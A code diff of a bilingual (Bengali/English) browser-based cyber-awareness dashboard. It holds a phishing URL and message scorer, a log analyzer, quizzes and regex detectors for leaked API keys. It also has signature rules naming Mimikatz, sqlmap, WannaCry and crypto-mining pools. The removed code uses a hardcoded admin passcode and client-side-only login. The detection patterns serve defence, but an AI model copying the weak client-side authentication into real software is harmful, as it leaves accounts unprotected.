-      <button class="btn sm" id="cmdGo">Go</button>
-    </div>
+      const SECRETS = [
+        ['Google API Key', /\bAIza[0-9A-Za-z\-_]{35}\b/],
+        ['GitHub Token', /\b(ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{20,}\b/],
+        ['API/Secret Key', /\b(sk|rk)_(live|test)?_[A-Za-z0-9]{16,}\b/],
+        ['AWS Key', /\bAKIA[0-9A-Z]{16}\b/]
+      ];
 
-    <!-- DASHBOARD -->
-    <section id="dash" class="panel active">
-      <div class="panel-top">
-        <h3>🏠 Dashboard & Incident Timeline</h3>
-        <div class="panel-actions"><button class="btn sec sm" onclick="closePanel()">✕ Close</button></div>
-      </div>
-      <div class="grid4">
-        <div class="stat"><div class="n" id="mScans">0</div><div style="font-size:.8rem;color:var(--muted)">Scans</div></div>
-        <div class="stat"><div class="n" style="color:var(--bad)" id="mThreats">0</div><div style="font-size:.8rem;color:var(--muted)">Threats</div></div>
-        <div class="stat"><div class="n" style="color:var(--ok)" id="mQuiz">0%</div><div style="font-size:.8rem;color:var(--muted)">Quiz Score</div></div>
-        <div class="stat"><div class="n" id="mRulesCount">0</div><div style="font-size:.8rem;color:var(--muted)">Active Rules</div></div>
-      </div>
-      <div class="box" id="timelineBox">Timeline empty.</div>
-    </section>
+      const CHECKLIST = [
+        'বিকাশ/নগদ/ব্যাংকে Authenticator 2FA চালু', 'আলাদা ও দীর্ঘ পাসওয়ার্ড', 'এনক্রিপ্টেড ব্যাকআপ', 'OS/ব্রাউজার অটো-আপডেট',
+        'অপরিচিত লিংক যাচাই', 'OTP/PIN শেয়ার না করা', 'HTTPS/VPN ব্যবহার', 'অফলাইন ব্যাকআপ',
+        'অ্যাপ পারমিশন রিভিউ', 'Ad/Script ব্লকার', 'স্প্যাম ফিল্টার', 'লগইন অ্যালার্ট মনিটর'
+      ];
 
-    <!-- AI INTENT LAB -->
-    <section id="ai" class="panel">
-      <div class="panel-top">
-        <h3>🤖 Intent-Aware AI Threat Assistant</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <textarea id="aiIn" placeholder="Describe what you feel or paste a suspicious link/log..."></textarea>
-      <div class="row">
-        <button class="btn" id="aiAnalyzeBtn">Understand & Analyze</button>
-        <button class="btn sec" id="aiDemoBtn">Sample Threat</button>
-      </div>
-      <div id="aiOut" class="box"></div>
-    </section>
+      const QUIZ = [
+        { q: '১. SMS-এর চেয়ে শক্তিশালী 2FA কোনটি?', opts: ['Authenticator/Passkey', 'সিকিউরিটি প্রশ্ন', 'একই পিন'], ans: 0 },
+        { q: '২. javascript:alert(1) কী নির্দেশ করে?', opts: ['নিরাপদ লিংক', 'XSS ঝুঁকি', 'SSL'], ans: 1 },
+        { q: '৩. OTP চাইলে কী করবেন?', opts: ['দিয়ে দেবেন', 'হেল্পলাইনে যাচাই', 'পিন লিখবেন'], ans: 1 },
+        { q: '৪. SQLi প্রতিরোধের উপায়?', opts: ['Parameterized Query', 'alert()', 'পোর্ট বন্ধ'], ans: 0 },
+        { q: '৫. Punycode (xn--) ঝুঁকি কী?', opts: ['ধীর গতি', 'নকল ডোমেইন', 'IPv6 ত্রুটি'], ans: 1 },
+        { q: '৬. SSH Brute-Force কমাতে?', opts: ['root চালু', 'Key auth + Fail2ban', 'ছোট পাসওয়ার্ড'], ans: 1 },
+        { q: '৭. innerHTML-এ ইনপুট বসালে?', opts: ['DOM XSS ঝুঁকি', 'CSS ঠিক হয়', 'কুকি বাঁচে'], ans: 0 },
+        { q: '৮. র‍্যানসমওয়্যার রিকভারি?', opts: ['মুক্তিপণ', '3-2-1 ব্যাকআপ', 'ক্যাশ'], ans: 1 }
+      ];
 
-    <!-- GOOGLE & DARK WEB -->
-    <section id="servers" class="panel">
-      <div class="panel-top">
-        <h3>🔎 Google & Dark Web / OSINT Servers</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <div class="grid2">
-        <div class="box" style="margin:0">
-          <h4>Google Search Server</h4>
-          <input id="gQuery" placeholder="Domain, IP, phone, or indicator..." />
-          <div class="row">
-            <button class="btn" id="gRun">Google</button>
-            <button class="btn sec" id="gScamRun">Scam Dork</button>
-            <button class="btn sec" id="gVtRun">VirusTotal</button>
-          </div>
-        </div>
-        <div class="box" style="margin:0">
-          <h4>Dark Web / Breach Server (Worker Hook)</h4>
-          <input id="dwQuery" placeholder="Email, domain, or handle..." />
-          <input id="dwProxy" class="mono" placeholder="Worker Base URL (https://...workers.dev)" />
-          <div class="row">
-            <button class="btn" id="dwCheck">Check Breach</button>
-            <button class="btn sec" id="dwPasteDork">Paste OSINT</button>
-          </div>
-          <div id="dwOut" class="box">Ready.</div>
-        </div>
-      </div>
-    </section>
+      let toastTimer = null;
+      const toast = (m) => { const el = $('toast'); el.textContent = m; el.classList.remove('hidden'); clearTimeout(toastTimer); toastTimer = setTimeout(() => el.classList.add('hidden'), 2200); };
 
-    <!-- MALWARE & CUSTOM RULES -->
-    <section id="malware" class="panel">
-      <div class="panel-top">
-        <h3>🦠 Malware, Hacking Tools & Custom Rules</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <input id="malFile" type="file" />
-      <textarea id="malIn" class="mono" placeholder="Paste script, tool name, or IOC..."></textarea>
-      <button class="btn" id="malRun">Deep Scan</button>
-      <div id="malOut" class="box"></div>
-      <div class="grid2" style="margin-top:12px;">
-        <input id="ruleName" placeholder="Custom Rule Name" />
-        <input id="rulePattern" class="mono" placeholder="Keyword or Regex (e.g. cobalt|beacon)" />
-      </div>
-      <button class="btn sec sm" id="addRuleBtn">+ Add Custom Rule</button>
-      <table><thead><tr><th>Signature</th><th>Category</th><th>Severity</th><th>Defense</th></tr></thead><tbody id="sigRows"></tbody></table>
-    </section>
+      const applyTheme = (t) => {
+        const mode = t === 'light' ? 'light' : 'dark';
+        document.documentElement.setAttribute('data-theme', mode);
+        localStorage.setItem(K.theme, mode);
+        $('theme-toggle-btn').textContent = mode === 'dark' ? '☀️ লাইট' : '🌙 ডার্ক';
+      };
 
-    <!-- HEADER & CSP AUDIT -->
-    <section id="headers" class="panel">
-      <div class="panel-top">
-        <h3>🧱 Security Header & CSP Auditor</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <textarea id="hdrIn" class="mono" placeholder="Paste HTTP response headers..."></textarea>
-      <div class="row">
-        <button class="btn" id="hdrAuditBtn">Audit Headers</button>
-        <button class="btn sec" id="hdrSampleBtn">Load Sample</button>
-      </div>
-      <div id="hdrOut" class="box"></div>
-    </section>
+      const switchTab = (tab) => {
+        const valid = ['overview', 'phishing', 'logs', 'guard', 'awareness'];
+        const target = valid.includes(tab) ? tab : 'overview';
+        localStorage.setItem(K.tab, target);
+        document.querySelectorAll('[role="tab"]').forEach((b) => b.setAttribute('aria-selected', String(b.dataset.tab === target)));
+        valid.forEach((id) => $('panel-' + id).classList.toggle('hidden', id !== target));
+      };
 
-    <!-- PHISHING & LOGS -->
-    <section id="phish" class="panel">
-      <div class="panel-top">
-        <h3>🎣 Phishing & Log Monitor</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <div class="grid2">
-        <div class="box" style="margin:0">
-          <input id="phIn" placeholder="https://example.com or xn--..." />
-          <button class="btn" id="phRun">Scan URL</button>
-          <div id="phOut" class="box"></div>
-        </div>
-        <div class="box" style="margin:0">
-          <textarea id="lgIn" class="mono" placeholder="Failed password for root from 185.220.101.45 port 44322 ssh2"></textarea>
-          <button class="btn" id="lgRun">Analyze Logs</button>
-          <div id="lgOut" class="box"></div>
-        </div>
-      </div>
-    </section>
+      document.querySelectorAll('[data-clear]').forEach((b) => { b.onclick = () => { const i = $(b.dataset.clear); if (i) { i.value = ''; i.focus(); } }; });
+      document.querySelectorAll('[role="tab"]').forEach((b) => { b.onclick = () => switchTab(b.dataset.tab); });
+      document.querySelectorAll('[data-goto]').forEach((b) => { b.onclick = () => switchTab(b.dataset.goto); });
+      document.addEventListener('keydown', (e) => { if (e.key === 'Escape') switchTab('overview'); });
+      $('theme-toggle-btn').onclick = () => applyTheme(document.documentElement.getAttribute('data-theme') === 'dark' ? 'light' : 'dark');
+      $('header-score-btn').onclick = () => switchTab('awareness');
 
-    <!-- QUIZ -->
-    <section id="quiz" class="panel">
-      <div class="panel-top">
-        <h3>🎓 Cyber Defence Quiz</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <div id="quizContainer" class="box"></div>
-      <button class="btn" id="quizSubmit">Submit Quiz</button>
-      <div id="quizResult" class="box"></div>
-    </section>
+      // Phishing & AI
+      let phishMode = 'url', lastReport = '';
+      const setPhishMode = (m) => {
+        phishMode = m === 'msg' ? 'msg' : 'url';
+        $('phish-url-box').classList.toggle('hidden', phishMode !== 'url');
+        $('phish-msg-box').classList.toggle('hidden', phishMode !== 'msg');
+        $('phish-mode-url').className = (phishMode === 'url' ? 'btn-primary' : 'btn-secondary') + ' px-3 py-1.5 rounded-lg text-xs font-medium';
+        $('phish-mode-msg').className = (phishMode === 'msg' ? 'btn-primary' : 'btn-secondary') + ' px-3 py-1.5 rounded-lg text-xs font-medium';
+      };
+      const renderPhish = (target, score, reasons, actions) => {
+        const s = Math.max(0, Math.min(100, score));
+        $('phish-result').classList.remove('hidden');
+        $('phish-target').textContent = target;
+        $('phish-score').textContent = bn(s);
+        const badge = $('phish-badge');
+        badge.className = (s >= 60 ? 'badge-danger' : s >= 25 ? 'badge-warn' : 'badge-safe') + ' px-2.5 py-0.5 rounded-full text-xs font-semibold mr-2';
+        badge.textContent = s >= 60 ? 'উচ্চ ঝুঁকি' : s >= 25 ? 'মাঝারি' : 'নিরাপদ';
+        $('phish-verdict-title').textContent = s >= 60 ? 'সম্ভাব্য ফিশিং/অ্যাটাক' : s >= 25 ? 'সতর্কতা প্রয়োজন' : 'বড় সংকেত মেলেনি';
+        $('phish-reasons').innerHTML = (reasons.length ? reasons : ['কোনো ঝুঁকি মেলেনি।']).map((r) => `<li class="sub-surface rounded-lg px-3 py-2">${esc(r)}</li>`).join('');
+        $('phish-actions').innerHTML = actions.map((a) => `<li class="sub-surface rounded-lg px-3 py-2">${esc(a)}</li>`).join('');
+        $('phish-meta').textContent = new Date().toLocaleTimeString('bn-BD');
+        lastReport = `লক্ষ্য: ${target}\nস্কোর: ${s}/100\nকারণ: ${reasons.join(', ')}`;
+        const hist = rd(K.hist, []); hist.unshift({ target: target.slice(0, 70), score: s, at: new Date().toLocaleTimeString('bn-BD') });
+        wr(K.hist, hist.slice(0, 8)); renderHist();
+      };
+      const renderHist = () => {
+        const hist = rd(K.hist, []);
+        $('phish-history').innerHTML = hist.length ? hist.map((h) => `<div class="flex justify-between py-1 border-b border-[var(--border)] last:border-0"><span class="mono-scroll truncate">${esc(h.target)}</span><span class="font-semibold">${bn(h.score)}/100</span></div>`).join('') : 'এখনো কোনো স্ক্যান নেই।';
+      };
+      $('phish-mode-url').onclick = () => setPhishMode('url');
+      $('phish-mode-msg').onclick = () => setPhishMode('msg');
+      $('phish-url-scan').onclick = () => {
+        const v = $('phish-url-input').value.trim(); if (!v) return toast('URL লিখুন।');
+        let sc = 0; const r = [];
+        if (/^javascript:/i.test(v)) { sc += 90; r.push('javascript: প্রোটোকল'); }
+        if (/^http:\/\//i.test(v)) { sc += 25; r.push('HTTP'); }
+        if (/xn--/i.test(v)) { sc += 35; r.push('Punycode'); }
+        if (/@/.test(v)) { sc += 30; r.push('@ ট্রিক'); }
+        if (/(bka5h|nagad-verify|otp|login-update)/i.test(v)) { sc += 35; r.push('ফিশিং কীওয়ার্ড'); }
+        renderPhish(v, sc, r, ['অফিশিয়াল ডোমেইনে যান।']);
+      };
+      $('phish-msg-scan').onclick = () => {
+        const v = $('phish-msg-input').value.trim(); if (!v) return toast('মেসেজ লিখুন।');
+        const hits = BASE_THREATS.filter((t) => t.rx.test(v));
+        let sc = hits.length * 30; const r = hits.map((h) => h.name);
+        if (/(otp|ওটিপি|pin|পিন|ব্লক|জরুরি)/i.test(v)) { sc += 35; r.push('OTP/জরুরি চাপ'); }
+        if (/https?:\/\/\S+/i.test(v)) { sc += 20; r.push('বাহ্যিক লিংক'); }
+        const goto = /sqlmap|log|ssh/i.test(v) ? 'logs' : 'phishing';
+        renderPhish(v.slice(0, 100), sc, r, [`প্রস্তাবিত ট্যাব: ${goto}`]);
+      };
+      document.querySelectorAll('[data-sample-url]').forEach((b) => { b.onclick = () => { setPhishMode('url'); $('phish-url-input').value = b.dataset.sampleUrl; $('phish-url-scan').click(); }; });
+      document.querySelectorAll('[data-sample-msg]').forEach((b) => { b.onclick = () => { setPhishMode('msg'); $('phish-msg-input').value = b.dataset.sampleMsg === 'bkash' ? 'জরুরি! বিকাশ OTP দিন।' : 'লটারি জিতেছেন, লিংকে ক্লিক করুন।'; $('phish-msg-scan').click(); }; });
+      $('phish-copy-report').onclick = async () => { if (lastReport) { try { await navigator.clipboard.writeText(lastReport); toast('কপি হয়েছে।'); } catch {} } };
+      $('phish-clear-hist').onclick = () => { localStorage.removeItem(K.hist); renderHist(); };
 
-    <!-- VAULT & ADMIN -->
-    <section id="vault" class="panel">
-      <div class="panel-top">
-        <h3>🔐 AES-GCM Vault, Passkey & Admin Audit</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <div class="grid2">
-        <div class="box" style="margin:0">
-          <input id="vMaster" type="password" placeholder="Master Passphrase" />
-          <input id="vSite" placeholder="Site / Account" />
-          <input id="vPass" placeholder="Secret / Password" />
-          <div class="row">
-            <button class="btn" id="vSave">Encrypt & Save</button>
-            <button class="btn sec" id="vOpen">Decrypt All</button>
-            <button class="btn sec" id="passkeyBtn">Register Passkey</button>
-          </div>
-          <div id="vOut" class="box"></div>
-        </div>
-        <div class="box" style="margin:0">
-          <input id="admCode" type="password" placeholder="Admin Passcode (ADMIN-SHIELD-2026)" />
-          <div class="row" id="admActions">
-            <button class="btn" id="admView">View Login Audit</button>
-          </div>
-          <table><thead><tr><th>Time</th><th>User</th><th>Method</th><th>Status</th></tr></thead><tbody id="admRows"></tbody></table>
-        </div>
-      </div>
-    </section>
-
-    <!-- CUSTOMIZE -->
-    <section id="custom" class="panel">
-      <div class="panel-top">
-        <h3>⚙️ Workspace Customization</h3>
-        <div class="panel-actions">
-          <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-          <button class="btn sec sm" onclick="closePanel()">✕</button>
-        </div>
-      </div>
-      <div class="grid2">
-        <div class="box" style="margin:0">
-          <label>Accent Color</label>
-          <select id="accentSel">
-            <option value="blue">Shield Blue</option>
-            <option value="cyan">Cyber Cyan</option>
-            <option value="emerald">Defence Emerald</option>
-            <option value="violet">SOC Violet</option>
-          </select>
-          <label><input type="checkbox" id="compactChk" style="width:auto;margin-right:6px;"> Compact Density Mode</label>
-        </div>
-        <div class="box" style="margin:0">
-          <div class="mono" id="passkeyStatus">Passkey: Not registered</div>
-          <button class="btn bad sm" style="margin-top:8px" id="resetPrefBtn">Reset Local Prefs</button>
-        </div>
-      </div>
-    </section>
-  </main>
-</div>
-
-<script>
-const esc=s=>String(s??'').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
-const K={users:'v7_users',sess:'v7_sess',audit:'v7_audit',vault:'v7_vault',stats:'v7_stats',lang:'v7_lang',rules:'v7_rules',timeline:'v7_tl',pref:'v7_pref'};
-const rd=(k,d)=>{try{return JSON.parse(localStorage.getItem(k)||JSON.stringify(d))}catch{return d}};
-const wr=(k,v)=>localStorage.setItem(k,JSON.stringify(v));
-
-const I18N={
-  en:{sub:'Sign in or create an account to continue',google:'Continue with Google Account',dash:'Dashboard',ai:'AI Intent Lab',servers:'Google & Dark Web',malware:'Malware & Rules',headers:'Header & CSP Audit',phish:'Phishing & Logs',quiz:'Cyber Quiz',vault:'Vault & Admin',custom:'Customize'},
-  bn:{sub:'চালিয়ে যেতে লগইন করুন বা অ্যাকাউন্ট তৈরি করুন',google:'Google অ্যাকাউন্ট দিয়ে চালিয়ে যান',dash:'ড্যাশবোর্ড',ai:'AI ইন্টেন্ট ল্যাব',servers:'Google ও Dark Web',malware:'ম্যালওয়্যার ও রুলস',headers:'Header ও CSP অডিট',phish:'ফিশিং ও লগ',quiz:'সাইবার কুইজ',vault:'ভল্ট ও অ্যাডমিন',custom:'কাস্টমাইজ'},
-  ar:{sub:'سجل الدخول أو أنشئ حساباً للمتابعة',google:'المتابعة باستخدام حساب Google',dash:'لوحة التحكم',ai:'مختبر النوايا',servers:'Google والويب المظلم',malware:'البرمجيات والقواعد',headers:'تدقيق الترويسات',phish:'التصيد والسجلات',quiz:'اختبار الأمان',vault:'الخزنة والمشرف',custom:'تخصيص'}
-};
-function applyLang(l){
-  const lang=I18N[l]?l:'en';wr(K.lang,lang);
-  document.documentElement.lang=lang;document.documentElement.dir=lang==='ar'?'rtl':'ltr';
-  document.getElementById('gateLang').value=lang;document.getElementById('appLang').value=lang;
-  document.getElementById('gateSub').textContent=I18N[lang].sub;
-  document.getElementById('googleBtnText').textContent=I18N[lang].google;
-  document.querySelectorAll('#nav button').forEach(b=>{const k=b.dataset.i18n;if(I18N[lang][k])b.textContent=I18N[lang][k]});
-}
-document.getElementById('gateLang').onchange=e=>applyLang(e.target.value);
-document.getElementById('appLang').onchange=e=>applyLang(e.target.value);
-
-function openTab(t){
-  document.querySelectorAll('#nav button,.panel').forEach(e=>e.classList.remove('active'));
-  const btn=document.querySelector(`#nav button[data-t="${t}"]`);
-  if(btn){btn.classList.add('active');btn.scrollIntoView({behavior:'smooth',inline:'center',block:'nearest'})}
-  const el=document.getElementById(t);if(el)el.classList.add('active');
-}
-function closePanel(){openTab('dash')}
-document.addEventListener('keydown',e=>{if(e.key==='Escape'&&document.getElementById('appShell').style.display!=='none')closePanel()});
-document.querySelectorAll('#nav button').forEach(b=>b.onclick=()=>openTab(b.dataset.t));
-
-function addTL(msg){const tl=rd(K.timeline,[]);tl.unshift(`[${new Date().toLocaleTimeString()}] ${msg}`);wr(K.timeline,tl.slice(0,25));renderTL()}
-function renderTL(){const tl=rd(K.timeline,[]);document.getElementById('timelineBox').innerHTML=tl.length?tl.map(x=>`<div class="mono" style="font-size:.8rem;padding:4px 0;border-bottom:1px solid var(--border)">${esc(x)}</div>`).join(''):'Timeline empty.'}
-
-async function sha256(v){const b=await crypto.subtle.digest('SHA-256',typeof v==='string'?new TextEncoder().encode(v):v);return Array.from(new Uint8Array(b)).map(x=>x.toString(16).padStart(2,'0')).join('')}
-function safeRegex(pat){try{return new RegExp(pat,'i')}catch{return null}}
-function logAudit(user,method,status){const a=rd(K.audit,[]);a.unshift({time:new Date().toLocaleTimeString(),user,method,status});wr(K.audit,a.slice(0,100))}
-function bumpStat(threat=false){const s=rd(K.stats,{scans:0,threats:0,quiz:0});s.scans++;if(threat)s.threats++;wr(K.stats,s);renderStats()}
-function renderStats(){const s=rd(K.stats,{scans:0,threats:0,quiz:0});document.getElementById('mScans').textContent=s.scans;document.getElementById('mThreats').textContent=s.threats;document.getElementById('mQuiz').textContent=s.quiz+'%';document.getElementById('mRulesCount').textContent=getRules().length}
-
-// Auth
-let isCreateMode=false;
-document.getElementById('modeLoginBtn').onclick=()=>{isCreateMode=false;document.getElementById('authName').style.display='none';document.getElementById('authSubmitBtn').textContent='Sign In'};
-document.getElementById('modeCreateBtn').onclick=()=>{isCreateMode=true;document.getElementById('authName').style.display='block';document.getElementById('authSubmitBtn').textContent='Create Account'};
-function enterApp(user,method){
-  wr(K.sess,{user,method,at:Date.now()});logAudit(user,method,'SUCCESS');addTL(`Sign-in: ${user} (${method})`);
-  document.getElementById('authGate').style.display='none';document.getElementById('appShell').style.display='block';
-  document.getElementById('userLabel').textContent=`${user} (${method})`;renderStats();renderTL();
-}
-document.getElementById('googleSignInBtn').onclick=()=>{const e=(document.getElementById('authEmail').value.trim()||'learner.google@gmail.com').toLowerCase();enterApp(e,'Google')};
-document.getElementById('authSubmitBtn').onclick=async()=>{
-  const email=document.getElementById('authEmail').value.trim().toLowerCase(),pass=document.getElementById('authPass').value,msg=document.getElementById('gateMsg');
-  if(!email||pass.length<8){msg.style.display='block';msg.textContent='Valid email & 8+ char password required.';return}
-  const ph=await sha256(email+':'+pass),users=rd(K.users,[]);
-  if(isCreateMode){if(users.some(u=>u.email===email)){msg.style.display='block';msg.textContent='Already exists.';return}users.push({email,ph});wr(K.users,users);enterApp(email,'Created')}
-  else{const u=users.find(x=>x.email===email);if(!u||u.ph!==ph){logAudit(email,'Email','FAILED');msg.style.display='block';msg.textContent='Invalid credentials.';return}enterApp(email,'Email')}
-};
-document.getElementById('signOutBtn').onclick=()=>{const s=rd(K.sess,null);if(s)logAudit(s.user,s.method,'SIGNOUT');localStorage.removeItem(K.sess);document.getElementById('appShell').style.display='none';document.getElementById('authGate').style.display='grid'};
-
-// Network & Command Bar
-function updateNet(){const on=navigator.onLine;document.getElementById('netDot').style.background=on?'var(--ok)':'var(--bad)';document.getElementById('netText').textContent=on?'Online':'Offline'}
-window.addEventListener('online',updateNet);window.addEventListener('offline',updateNet);updateNet();
-document.getElementById('themeBtn').onclick=()=>{const d=document.documentElement;d.setAttribute('data-theme',d.getAttribute('data-theme')==='dark'?'light':'dark')};
-function runCmd(){
-  const q=document.getElementById('cmdInput').value.toLowerCase().trim();
-  if(!q||q==='esc'||q==='home')return closePanel();
-  if(q.includes('ai')||q.includes('intent'))return openTab('ai');
-  if(q.includes('dark')||q.includes('google')||q.includes('osint'))return openTab('servers');
-  if(q.includes('mal')||q.includes('rule')||q.includes('tool'))return openTab('malware');
-  if(q.includes('hdr')||q.includes('csp'))return openTab('headers');
-  if(q.includes('phish')||q.includes('log'))return openTab('phish');
-  if(q.includes('quiz'))return openTab('quiz');
-  if(q.includes('vault')||q.includes('admin')||q.includes('pass'))return openTab('vault');
-  if(q.includes('cust')||q.includes('pref'))return openTab('custom');
-}
-document.getElementById('cmdGo').onclick=runCmd;
-document.getElementById('cmdInput').addEventListener('keydown',e=>{if(e.key==='Enter')runCmd()});
-
-// Rules & Intent AI
-const BASE_RULES=[
-  ['WannaCry','Malware','Critical','wannacry|wcry','Disable SMBv1 & offline backups'],
-  ['Mimikatz','Hacking Tool','Critical','mimikatz|sekurlsa','Credential Guard & MFA'],
-  ['sqlmap','Hacking Tool','High','sqlmap','Parameterized queries & WAF'],
-  ['XMRig','Malware','High','xmrig|stratum\\+tcp','Block pools & monitor CPU'],
-  ['Punycode Spoof','Edge Case','High','xn--[a-z0-9-]+','Verify IDN domains']
-];
-function getRules(){return [...BASE_RULES,...rd(K.rules,[])]}
-function scanWithSafeRules(text){
-  const src=String(text||'');
-  return getRules().filter(r=>{const rx=safeRegex(r[3]);return rx?rx.test(src):src.toLowerCase().includes(String(r[3]||'').toLowerCase())});
-}
-function renderRules(){document.getElementById('sigRows').innerHTML=getRules().map(r=>`<tr><td><b>${esc(r[0])}</b></td><td>${esc(r[1])}</td><td><span class="pill ${r[2]==='Critical'?'bad':'warn'}">${esc(r[2])}</span></td><td>${esc(r[4])}</td></tr>`).join('');renderStats()}
-document.getElementById('addRuleBtn').onclick=()=>{
-  const n=document.getElementById('ruleName').value.trim(),p=document.getElementById('rulePattern').value.trim();
-  if(!n||!p)return;const c=rd(K.rules,[]);c.push([n,'Custom','High',p,'Custom rule match']);wr(K.rules,c);renderRules();addTL(`Custom rule added: ${n}`);
-};
-renderRules();
-
-document.getElementById('aiDemoBtn').onclick=()=>{document.getElementById('aiIn').value='I got an urgent OTP link http://xn--bkash-43d.xyz with sqlmap payload';document.getElementById('aiAnalyzeBtn').click()};
-document.getElementById('aiAnalyzeBtn').onclick=()=>{
-  const t=document.getElementById('aiIn').value.trim();if(!t)return;
-  const tl=t.toLowerCase();
-  let targetTab='ai',intent='Threat Triage';
-  if(tl.includes('password')||tl.includes('vault')||tl.includes('passkey')){intent='Credential Protection';targetTab='vault'}
-  else if(tl.includes('header')||tl.includes('csp')){intent='Header Hardening';targetTab='headers'}
-  else if(tl.includes('dark')||tl.includes('leak')||tl.includes('breach')){intent='Breach OSINT';targetTab='servers'}
-  const hits=scanWithSafeRules(t);
-  const sc=Math.min(100,hits.length*35+(/http:\/\//i.test(t)?20:0)+(/(otp|pin|urgent|verify)/i.test(t)?20:0));
-  bumpStat(sc>=30);addTL(`AI Intent (${intent}): risk ${sc}/100`);
-  document.getElementById('aiOut').innerHTML=`<span class="pill ${sc>=60?'bad':sc>=30?'warn':'ok'}">Risk ${sc}/100</span> <b>Intent:</b> ${esc(intent)}<br><button class="btn sec sm" style="margin-top:8px" onclick="openTab('${targetTab}')">Open Recommended Module →</button>`;
-};
-
-// Servers, Malware, Headers, Phishing, Logs
-const gq=()=>document.getElementById('gQuery').value.trim();
-document.getElementById('gRun').onclick=()=>{if(gq())window.open('https://www.google.com/search?q='+encodeURIComponent(gq()),'_blank','noopener,noreferrer')};
-document.getElementById('gScamRun').onclick=()=>{if(gq())window.open('https://www.google.com/search?q='+encodeURIComponent(gq()+' scam OR phishing'),'_blank','noopener,noreferrer')};
-document.getElementById('gVtRun').onclick=()=>{if(gq())window.open('https://www.virustotal.com/gui/search/'+encodeURIComponent(gq()),'_blank','noopener,noreferrer')};
-document.getElementById('dwCheck').onclick=async()=>{const q=document.getElementById('dwQuery').value.trim(),px=(document.getElementById('dwProxy').value.trim()||localStorage.getItem('v7_worker')||'').replace(/\/$/,'');if(!q)return;if(px){try{const r=await fetch(`${px}/breach-check`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({indicator:q})});document.getElementById('dwOut').innerHTML=`<span class="pill ok">Worker ${r.status}</span> Checked ${esc(q)}`;return}catch{}}const h=await sha256(q.toLowerCase());document.getElementById('dwOut').innerHTML=`<span class="pill warn">OSINT</span> SHA-256 prefix: <span class="mono">${h.slice(0,16)}…</span>`};
-document.getElementById('dwPasteDork').onclick=()=>{const q=document.getElementById('dwQuery').value.trim();if(q)window.open('https://www.google.com/search?q='+encodeURIComponent(`site:pastebin.com "${q}"`),'_blank','noopener,noreferrer')};
-
-document.getElementById('malRun').onclick=async()=>{const f=document.getElementById('malFile').files[0];let t=document.getElementById('malIn').value,hash='';if(f){const b=await f.arrayBuffer();hash=await sha256(b);const s=new TextDecoder('utf-8',{fatal:false}).decode(b.slice(0,65536));if(!/[\x00-\x08\x0E-\x1F]/.test(s))t+='\n'+s}const hits=scanWithSafeRules(t);bumpStat(hits.length>0);addTL(`Malware scan: ${hits.length} hits`);document.getElementById('malOut').innerHTML=`<span class="pill ${hits.length?'bad':'ok'}">${hits.length} hits</span> ${hash?`<div class="mono" style="font-size:.75rem">SHA-256: ${hash}</div>`:''}`};
-
-document.getElementById('hdrSampleBtn').onclick=()=>{document.getElementById('hdrIn').value='Strict-Transport-Security: max-age=31536000\nX-Content-Type-Options: nosniff';document.getElementById('hdrAuditBtn').click()};
-document.getElementById('hdrAuditBtn').onclick=()=>{
-  const h=document.getElementById('hdrIn').value;
-  const checks=[['Content-Security-Policy',/content-security-policy/i],['Strict-Transport-Security',/strict-transport-security/i],['X-Frame-Options',/x-frame-options/i],['X-Content-Type-Options',/x-content-type-options/i]];
-  const missing=checks.filter(c=>!c[1].test(h)).map(c=>c[0]);
-  bumpStat(missing.length>0);
-  document.getElementById('hdrOut').innerHTML=`<span class="pill ${missing.length?'warn':'ok'}">${missing.length?missing.length+' Missing':'Strong Headers'}</span><div style="margin-top:6px">${missing.length?'Missing: '+esc(missing.join(', ')):'All core headers present.'}</div>`;
-};
-
-document.getElementById('phRun').onclick=()=>{const v=document.getElementById('phIn').value.trim();if(!v)return;const bad=/http:\/\//i.test(v)||/xn--/i.test(v)||/(otp|pin|verify|free)/i.test(v);bumpStat(bad);document.getElementById('phOut').innerHTML=`<span class="pill ${bad?'bad':'ok'}">${bad?'Suspicious':'Looks Clean'}</span>`};
-document.getElementById('lgRun').onclick=()=>{const l=document.getElementById('lgIn').value.split('\n').filter(Boolean);const hits=l.filter(x=>/(failed password|union\s+select|<script)/i.test(x));bumpStat(hits.length>0);document.getElementById('lgOut').innerHTML=`<span class="pill ${hits.length?'bad':'ok'}">Lines: ${l.length} | Hits: ${hits.length}</span>`};
-
-// Quiz
-const QS=[['1. Safer against SQLi?',['String concat','Parameterized query'],1],['2. IDN homograph indicator?',['xn-- prefix','https://'],0]];
-document.getElementById('quizContainer').innerHTML=QS.map((q,i)=>`<div style="margin-bottom:8px"><b>${q[0]}</b><br>${q[1].map((o,j)=>`<label style="margin-right:12px"><input type="radio" name="q${i}" value="${j}"> ${o}</label>`).join('')}</div>`).join('');
